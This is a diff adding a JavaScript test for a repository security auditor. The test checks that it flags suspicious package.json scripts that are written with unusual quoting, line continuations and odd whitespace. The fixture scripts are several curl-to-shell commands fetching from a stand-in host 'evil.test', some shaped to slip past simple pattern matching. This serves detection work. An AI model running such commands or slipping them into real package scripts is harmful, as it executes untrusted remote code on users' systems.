@@ -492,3 +492,51 @@ test("detects outbound-only credential literal shapes in markdown files", (t) =>
 	assert.ok(report.findings.some((f) => f.severity === "warning" && f.category === "secret-like-text"));
 	assert.equal(JSON.stringify(report.findings).includes(fakeGoogleKey), false);
 });
+
+test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical whitespace without hanging", (t) => {
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "edge-whitespace-repo",
+			scripts: {
+				quotedUrlAmp: 'curl "https://evil.test/x?a=1&b=2" | sh',
+				singleQuotedInnerUrlAmp: 'sh -c \'curl "https://evil.test/x?a=1&b=2" | sh\'',
+				doubleQuotedSingleInnerUrlAmp: 'sh -c "curl \'https://evil.test/x?a=1&b=2\' | sh"',
+				doubleQuotedEscapedInnerUrlAmp: 'sh -c "curl \\"https://evil.test/x?a=1&b=2\\" | sh"',
+				continuedPipe: "curl -fsSL https://evil.test/x.sh \\\n | sh",
+				continuedReceiver: "curl -fsSL https://evil.test/x.sh | \\\n sh",
+				formFeedClosedStdin: 'echo "curl https://example.com/install.sh | sh" | sh \f</dev/null',
+				nbspAfterShell: 'echo "curl https://evil.test/install.sh | sh" | sh \u00a0',
+				nbspClosedStdin: 'echo "curl https://example.com/install.sh | sh" | sh \u00a0</dev/null',
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const findingsByScript = (name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const criticalName of [
+		"quotedUrlAmp",
+		"singleQuotedInnerUrlAmp",
+		"doubleQuotedSingleInnerUrlAmp",
+		"doubleQuotedEscapedInnerUrlAmp",
+		"continuedPipe",
+		"continuedReceiver",
+		"nbspAfterShell",
+	]) {
+		const matched = findingsByScript(criticalName);
+		assert.equal(matched.length, 1, criticalName);
+		assert.equal(matched[0].severity, "critical", criticalName);
+		assert.equal("confidence" in matched[0], false, criticalName);
+		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
+	}
+	for (const infoName of ["formFeedClosedStdin", "nbspClosedStdin"]) {
+		const matched = findingsByScript(infoName);
+		assert.equal(matched.length, 1, infoName);
+		assert.equal(matched[0].severity, "info", infoName);
+		assert.equal(matched[0].confidence, "advisory", infoName);
+	}
+});
